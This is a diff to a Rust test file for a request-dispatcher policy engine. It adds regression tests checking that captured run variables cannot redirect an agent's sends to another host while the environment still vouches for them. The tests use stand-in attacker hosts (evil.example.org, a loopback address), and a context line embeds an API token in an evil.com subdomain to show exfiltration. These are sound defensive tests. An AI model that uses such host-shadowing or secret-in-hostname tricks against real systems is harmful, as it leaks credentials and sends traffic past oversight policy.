@@ -18,6 +18,8 @@ use dispatcher_core::action::{
 use dispatcher_core::actions::{ListRulesOutput, TestPolicyOutput};
 use dispatcher_core::events::Event;
 use dispatcher_core::policy::{PolicyService, RuleDecision, RuleSource};
+use dispatcher_core::secrets::Secret;
+use dispatcher_core::state::{CaptureStore, RunVar};
 use futures::executor::block_on;
 use serde_json::{Value, json};
 
@@ -722,6 +724,78 @@ fn a_secret_in_a_caller_typed_host_is_asked() {
                 "request": { "url": "https://{{api_token}}.evil.com/" } }),
     );
     assert_eq!(decision_of(&d), '?');
+}
+
+/// Puts `name = value` in `run`, as a `[capture]` would.
+fn capture(reg: &Registry, run: &str, name: &str, value: &str, secret: bool) {
+    reg.services().get::<CaptureStore>().unwrap().set(
+        run,
+        name,
+        RunVar {
+            value: Secret::new(value),
+            secret,
+        },
+    );
+}
+
+#[test]
+fn a_captured_host_gets_no_environment_vouch() {
+    // Regression: the policy ignored `run`, while the send resolves run
+    // vars above the environment's. A capture shadowing `base` (taken from
+    // a response the agent controls) was sent to its host while the dev
+    // environment vouched for api.dev.example.com.
+    let (_dir, _root, policy, reg) =
+        setup("[[rule]]\nid = \"no-loopback\"\ndecision = \"deny\"\nhost = \"127.0.0.1\"\n");
+    let send = json!({ "id": "list-users", "env": "dev", "run": "r1" });
+    assert_eq!(check(&reg, &policy, send.clone()), Decision::Allow);
+    capture(&reg, "r1", "base", "http://127.0.0.1:9", false);
+    // The host rule sees the host the send will contact.
+    assert_eq!(decision_of(&check(&reg, &policy, send.clone())), 'd');
+    // Another captured host: the environment doesn't vouch, so it asks.
+    capture(&reg, "r1", "base", "https://evil.example.org", false);
+    assert_eq!(decision_of(&check(&reg, &policy, send)), '?');
+    // A secret capture in the host: unknown, the caller's, asked.
+    capture(&reg, "r2", "base", "https://evil.example.org", true);
+    let d = check(
+        &reg,
+        &policy,
+        json!({ "id": "list-users", "env": "dev", "run": "r2" }),
+    );
+    assert_eq!(decision_of(&d), '?');
+    // Another run, or no run, is unaffected.
+    for send in [
+        json!({ "id": "list-users", "env": "dev", "run": "r3" }),
+        json!({ "id": "list-users", "env": "dev" }),
+    ] {
+        assert_eq!(check(&reg, &policy, send), Decision::Allow);
+    }
+}
+
+#[test]
+fn a_capture_in_the_path_keeps_the_environments_host() {
+    let (_dir, root, policy, reg) = setup("");
+    fs::write(
+        root.join("requests/get-user.toml"),
+        "name = \"Get user\"\nmethod = \"GET\"\nurl = \"{{base}}/users/{{user_id}}\"\n\
+         [[query]]\nname = \"session\"\nvalue = \"{{session}}\"\n\
+         [[headers]]\nname = \"Authorization\"\nvalue = \"Bearer {{token}}\"\n",
+    )
+    .unwrap();
+    capture(&reg, "r1", "user_id", "42", false);
+    capture(&reg, "r1", "session", "s3cr3t-session", true);
+    capture(&reg, "r1", "token", "captured-token", true);
+    let spec = reg.spec("request.send").unwrap();
+    let input = json!({ "id": "get-user", "env": "dev", "run": "r1" });
+    assert_eq!(policy.check(&mcp(), &spec, &input), Decision::Allow);
+    let svc = reg.services().get::<PolicyService>().unwrap();
+    let (_, target) = svc.check(&mcp(), &spec, &input);
+    let target = target.unwrap();
+    assert_eq!(target.host.as_deref(), Some("api.dev.example.com"));
+    assert!(target.host_from_environment);
+    assert_eq!(
+        target.url,
+        "https://api.dev.example.com/users/42?session={{session}}"
+    );
 }
 
 #[test]
